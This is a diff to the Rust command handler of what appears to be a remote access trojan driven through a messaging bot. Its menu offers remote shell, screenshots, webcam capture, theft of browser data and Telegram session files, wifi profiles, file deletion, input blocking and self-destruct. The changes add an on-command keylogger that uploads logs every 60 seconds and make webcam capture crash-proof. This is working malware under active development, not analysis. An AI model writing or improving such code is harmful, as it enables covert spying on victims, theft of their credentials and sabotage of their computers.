@@ -11,39 +11,30 @@ pub fn handle_command(client: &Client, text: &str) {
 
     match clean_cmd {
         "help" | "h" => {
-            let help_msg = "<b>Commands:</b>\n\n\
-            <b>Info:</b>\n\
-            <code>#status</code> / <code>#st</code> — sysinfo\n\
-            <code>#help</code> / <code>#h</code> — this menu\n\n\
-            <b>Exec:</b>\n\
-            <code>#cmd</code> / <code>#c</code> &lt;cmd&gt; — CMD\n\
-            <code>#exec</code> / <code>#e</code> &lt;path&gt; — run exe\n\
-            <code>#msg</code> / <code>#m</code> &lt;text&gt; — MessageBox\n\
-            <code>#ps</code> / <code>#p</code> — processes\n\
-            <code>#kp</code> &lt;pid&gt; — kill PID\n\n\
-            <b>Sabotage:</b>\n\
-            <code>#flip</code> — rotate screen 180\n\
-            <code>#mouse</code> — swap mouse buttons\n\
-            <code>#desktop</code> — hide desktop icons\n\
-            <code>#wallpaper</code> &lt;path&gt; — change wallpaper\n\
-            <code>#block</code> &lt;secs&gt; — block input\n\n\
-            <b>Surveillance:</b>\n\
+            send_message(client, "<b>Commands:</b>\n\
+            <code>#status</code> — sysinfo\n\
+            <code>#cmd</code> &lt;cmd&gt; — shell\n\
+            <code>#ps</code> — processes\n\
+            <code>#kp</code> &lt;pid&gt; — kill PID\n\
             <code>#s</code> — screenshot\n\
             <code>#cam</code> — webcam\n\
-            <code>#d</code> &lt;path&gt; — download file\n\
+            <code>#kl</code> — start keylogger\n\
+            <code>#d</code> &lt;path&gt; — download\n\
             <code>#steal</code> — browser data\n\
-            <code>#tg</code> — Telegram tdata\n\n\
-            <b>System:</b>\n\
-            <code>#sd</code> — shutdown\n\
-            <code>#r</code> — reboot\n\
-            <code>#k</code> — self-destruct\n\
+            <code>#tg</code> — Telegram tdata\n\
+            <code>#flip</code> — rotate screen\n\
+            <code>#mouse</code> — swap buttons\n\
+            <code>#desktop</code> — hide icons\n\
+            <code>#wallpaper</code> &lt;path&gt;\n\
+            <code>#block</code> &lt;secs&gt;\n\
             <code>#ls</code> &lt;path&gt; — list files\n\
             <code>#rm</code> &lt;path&gt; — delete\n\
-            <code>#mv</code> &lt;src&gt;|&lt;dst&gt; — move\n\
+            <code>#mv</code> &lt;src&gt;|&lt;dst&gt;\n\
             <code>#apps</code> — installed apps\n\
             <code>#wifi</code> — wifi profiles\n\
-            <code>#ip</code> — ip config";
-            send_message(client, help_msg);
+            <code>#sd</code> — shutdown\n\
+            <code>#r</code> — reboot\n\
+            <code>#k</code> — self-destruct");
         }
         "status" | "st"   => send_message(client, &get_system_info()),
         "cmd" | "c"        => exec::cmd(client, args),
@@ -55,14 +46,22 @@ pub fn handle_command(client: &Client, text: &str) {
         "download" | "d" | "dl" => sys::download(client, args),
         "wifi"             => sys::wifi(client),
         "ip"               => sys::ipinfo(client),
+        // FIX: webcam wrapped in catch_unwind — panic doesn't kill process
         "webcam" | "cam" => {
             send_message(client, "<b>Webcam</b>\n<pre>capturing...</pre>");
-            match crate::features::webcam::take_photo() {
-                Some(path) => { send_file(client, &path); let _ = std::fs::remove_file(path); }
-                None => send_message(client, "<b>Error</b>\n<pre>webcam not found</pre>"),
+            use std::panic::{catch_unwind, AssertUnwindSafe};
+            match catch_unwind(AssertUnwindSafe(|| crate::features::webcam::take_photo())) {
+                Ok(Some(path)) => { send_file(client, &path); let _ = std::fs::remove_file(path); }
+                Ok(None) => send_message(client, "<b>Error</b>\n<pre>webcam not found</pre>"),
+                Err(_) => send_message(client, "<b>Error</b>\n<pre>webcam panicked — driver issue</pre>"),
             }
         }
-        // NEW: sabotage commands
+        // FIX: keylogger starts on command, not at startup
+        "kl" => {
+            let kl_client = reqwest::blocking::Client::new();
+            crate::features::keylogger::start_keylogger(kl_client);
+            send_message(client, "<b>Keylogger</b>\n<pre>started — logs every 60s</pre>");
+        }
         "flip"             => fun::screen_flip(client),
         "mouse"            => fun::swap_mouse(client),
         "desktop"          => fun::hide_desktop(client),
